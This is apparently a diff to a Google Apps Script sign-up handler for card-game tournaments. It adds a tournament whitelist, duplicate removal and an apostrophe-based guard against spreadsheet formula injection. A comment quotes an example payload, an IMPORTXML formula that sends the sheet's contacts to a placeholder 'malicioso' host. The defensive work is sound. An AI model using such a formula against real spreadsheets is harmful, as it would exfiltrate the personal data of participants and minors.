@@ -6,6 +6,10 @@
 
 var ABA = 'Inscrições';
 
+/* Os únicos torneios em que dá para se inscrever. O corpo do POST vem de fora:
+   sem esta lista, qualquer texto entraria na planilha como se fosse torneio. */
+var TORNEIOS = ['pokemon-standard', 'one-piece', 'yugioh', 'lorcana', 'riftbound'];
+
 /* Limite de vagas por torneio. ESTA é a lista que vale — o site só mostra,
    quem recusa é aqui. Torneio ausente desta lista = sem limite. */
 var LIMITES = {
@@ -44,7 +48,11 @@ function doPost(e) {
     // isca anti-robô: humano nunca vê o campo, então nunca o preenche
     if (texto(d.sobrenome)) return json({ ok: true });
 
-    var torneios = Array.isArray(d.torneios) ? d.torneios.map(texto).filter(String) : [];
+    // Sem o unico(), 50 repetições do mesmo id numa inscrição contavam como 50
+    // vagas em contar(): duas requisições esgotariam o lote inteiro.
+    var torneios = unico(Array.isArray(d.torneios) ? d.torneios.map(texto).filter(String) : []);
+    var desconhecidos = torneios.filter(function (t) { return TORNEIOS.indexOf(t) === -1; });
+    if (desconhecidos.length) return erro('Torneio desconhecido: ' + desconhecidos.join(', ') + '.');
     var nome  = texto(d.nome);
     var email = texto(d.email);
     var fone  = texto(d.whatsapp);
@@ -80,9 +88,10 @@ function doPost(e) {
       });
     }
 
+    // celula() em tudo que é texto livre: a planilha executa fórmula ao abrir.
     sheet.appendRow([
-      new Date(), nome, fone, email, nasc, idade,
-      texto(d.responsavel), texto(d.playerId), torneios.join(', '), 'Sim'
+      new Date(), celula(nome), celula(fone), celula(email), celula(nasc), idade,
+      celula(d.responsavel), celula(d.playerId), celula(torneios.join(', ')), 'Sim'
     ]);
 
     ocupadas = contar(sheet);
@@ -133,7 +142,8 @@ function jaInscrito(sheet, email, torneios) {
   var vals = sheet.getRange(2, 1, n - 1, CABECALHO.length).getValues();
   var alvo = email.toLowerCase();
   for (var i = 0; i < vals.length; i++) {
-    if (String(vals[i][cE - 1]).trim().toLowerCase() !== alvo) continue;
+    // celula() pode ter posto um apóstrofo na frente (e-mail começando com '+')
+    if (String(vals[i][cE - 1]).trim().replace(/^'/, '').toLowerCase() !== alvo) continue;
     var ts = String(vals[i][cT - 1]).split(',').map(function (s) { return s.trim(); });
     for (var j = 0; j < torneios.length; j++) {
       if (ts.indexOf(torneios[j]) !== -1) return true;
@@ -153,7 +163,34 @@ function idadeNoEvento(nascimento) {
   return i;
 }
 
+/**
+ * Os caracteres que fazem a planilha tratar a célula como fórmula. Tabulação e
+ * retorno de carro entram porque são ignorados antes do primeiro caractere de
+ * verdade — `\t=1+1` é fórmula do mesmo jeito.
+ *
+ * Mesma regra de backend/src/lib/csv.js, pelo mesmo motivo: aqui o texto também
+ * é livre e vem de qualquer pessoa na internet.
+ */
+var INICIOS_DE_FORMULA = ['=', '+', '-', '@', '\t', '\r'];
+
+/**
+ * Um valor seguro para gravar na planilha.
+ *
+ * Sem isto, alguém se inscreve com o nome
+ * `=IMPORTXML("https://malicioso/?d="&CONCATENATE(A1:J99),"//a")` e a fórmula
+ * roda quando a organização abre a planilha, mandando para fora os telefones e
+ * e-mails de todo mundo — inclusive dos menores e seus responsáveis. O apóstrofo
+ * aparece na célula, e é de propósito: é o que neutraliza sem perder o conteúdo.
+ */
+function celula(v) {
+  var t = texto(v);
+  return INICIOS_DE_FORMULA.indexOf(t.charAt(0)) !== -1 ? "'" + t : t;
+}
+
 function texto(v) { return v == null ? '' : String(v).trim().slice(0, 200); }
+function unico(lista) {
+  return lista.filter(function (v, i) { return lista.indexOf(v) === i; });
+}
 function erro(msg) { return json({ ok: false, erro: msg }); }
 function json(obj) {
   return ContentService.createTextOutput(JSON.stringify(obj))
